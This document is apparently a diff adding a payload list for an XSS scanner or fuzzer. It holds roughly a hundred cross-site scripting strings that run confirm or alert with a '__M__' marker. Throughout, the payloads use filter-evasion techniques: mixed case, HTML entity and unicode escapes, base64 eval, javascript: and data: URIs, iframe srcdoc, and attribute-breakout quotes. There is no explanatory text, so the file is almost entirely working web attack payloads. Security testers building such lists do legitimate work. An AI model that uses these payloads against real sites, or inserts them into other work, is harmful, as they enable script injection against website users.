@@ -1,0 +1,98 @@
+<marquee behavior=alternate onbounce=alert('__M__')>
+<input type=hidden onbeforematch=alert('__M__') hidden=until-found>
+<button popovertarget=x>c</button><div popover id=x onbeforetoggle=alert('__M__')>x</div>
+<div style=content-visibility:auto oncontentvisibilityautostatechange=alert('__M__')>x</div>
+<svg onload=print('__M__')>
+<svg onload=console.log('__M__')>
+<svg onload=document.title='__M__'>
+<svg onload=document.location='__M__'>
+<svg onload=top.name='__M__'>
+<svg onload=throw '__M__'>
+<svg onload=alert?.(`__M__`)>
+<svg onload=self['con'+'firm']('__M__')>
+<svg onload=top['pro'+'mpt']('__M__')>
+<svg onload=\u0061lert('__M__')>
+<svg onload=\u0063onfirm('__M__')>
+<svg onload=&#97;lert('__M__')>
+<svg onload=&#99;onfirm('__M__')>
+<svg onload=&#x63;onfirm('__M__')>
+<svg onload=eval(atob('YWxlcnQoIl9fTV9fIik='))>
+<svg onload=eval(String.fromCharCode(99,111,110,102,105,114,109,40,39,95,95,77,95,95,39,41))>
+<svg onload=[].constructor.constructor('confirm("__M__")')()>
+<svg onload=window.constructor.constructor('confirm("__M__")')()>
+<img src=x onerror=confirm('__M__')>
+<img src=x onerror=window['ale'+'rt']('__M__')>
+<img src=x onerror=eval(atob('YWxlcnQoIl9fTV9fIik='))>
+<details open ontoggle=confirm('__M__')>
+<input autofocus onfocus=confirm('__M__')>
+<svg>x<set attributeName=onload to=confirm('__M__')>
+<svg ><set attributeName =onload to =confirm('__M__')>
+<svg>x<set attributeName=onload to=alert('__M__')>
+<svg>x<set attributeName=onload to=window['ale'+'rt']('__M__')>
+<svg><set attributeName=onmouseover to=confirm('__M__')>
+<svg><a><animate attributeName=href values=javascript:confirm('__M__') /></a></svg>
+<svg><a xlink:href=javascript:confirm('__M__')><text>x</text></a></svg>
+<svg><use href="data:image/svg+xml,<svg id='x' xmlns='http://www.w3.org/2000/svg'><image href=1 onerror='confirm(&quot;__M__&quot;)'/></svg>#x"></use></svg>
+<sVg oNlOaD=confirm('__M__')>
+<SvG/OnLoAd=confirm('__M__')>
+<svg oNlOaD=\u0063onfirm('__M__')>
+<svg onload=CONFIRM('__M__')>
+<svg onload=confirm.call(null,'__M__')>
+<svg onload>alert('__M__')
+<svg onload = confirm('__M__')>
+<svg onload=confirm`'__M__'`>
+<svg	onload	=	confirm('__M__')>
+<svg/onload=confirm('__M__')/>
+<svg%0aonload=confirm('__M__')>
+<svg%0donload=confirm('__M__')>
+<svg%0conload=confirm('__M__')>
+<svg/**/onload=confirm('__M__')>
+<svg on/**/load=confirm('__M__')>
+&#60;svg onload=confirm('__M__')&#62;
+&#x3c;svg onload=confirm('__M__')&#x3e;
+＜svg onload=confirm('__M__')＞
+"><svg onload=confirm('__M__')>
+"><img src=x onerror=confirm('__M__')>
+"><svg/onload=confirm('__M__')>
+"><details open ontoggle=confirm('__M__')>
+"><input autofocus onfocus=confirm('__M__')>
+" autofocus onfocus=confirm('__M__') x="
+" onfocus=confirm('__M__') autofocus="
+" onmouseover=confirm('__M__') x="
+" onpointerover=confirm('__M__') x="
+" onbeforetoggle=confirm('__M__') popover id=x x="
+" id=x popover onbeforetoggle=confirm('__M__') x="
+"&#x3e;&#x3c;svg onload=confirm('__M__')>
+`><svg onload=confirm('__M__')>
+'><svg onload=confirm('__M__')>
+'><img src=x onerror=confirm('__M__')>
+' autofocus onfocus=confirm('__M__') x='
+' onfocus=confirm('__M__') autofocus='
+'><details open ontoggle=confirm('__M__')>
+ onmouseover=confirm('__M__') 
+ onfocus=confirm('__M__') autofocus 
+<a href=javascript:confirm('__M__')>x</a>
+<a href="javascript:confirm('__M__')">x</a>
+<a href=javascript&colon;confirm('__M__')>x</a>
+<a href="javascript&colon;confirm('__M__')">x</a>
+<a href="&#106;avascript:confirm('__M__')">x</a>
+<a href="java&Tab;script:confirm('__M__')">x</a>
+<a href=JaVaScRiPt:confirm('__M__')>x</a>
+<a href=javascript://%0aconfirm('__M__')>x</a>
+a href=javascript:confirm('__M__')
+<form><button formaction=javascript:confirm('__M__')>x</button></form>
+<form action=javascript:confirm('__M__')><input type=submit>
+<button formaction=javascript:confirm('__M__')>x</button>
+<input type=submit formaction=javascript:confirm('__M__')>
+<meta http-equiv=refresh content=0;url=javascript:confirm('__M__')>
+<meta http-equiv=refresh content="0;url=javascript:confirm('__M__')">
+<object data=javascript:confirm('__M__')>
+<embed src=javascript:confirm('__M__')>
+<base href=javascript:confirm('__M__')//>
+<iframe src=javascript:confirm('__M__')>
+<iframe srcdoc="<script>confirm('__M__')</script>">
+<iframe srcdoc="&lt;script&gt;confirm('__M__')&lt;/script&gt;">
+<iframe srcdoc="&lt;img src=x onerror=confirm(&#39;__M__&#39;)&gt;">
+<iframe src="data:text/html,<script>confirm('__M__')</script>">
+<iframe src="data:text/html;base64,PHNjcmlwdD5jb25maXJtKCdfX01fXycpPC9zY3JpcHQ+">
+<object data="data:text/html,<script>confirm('__M__')</script>">
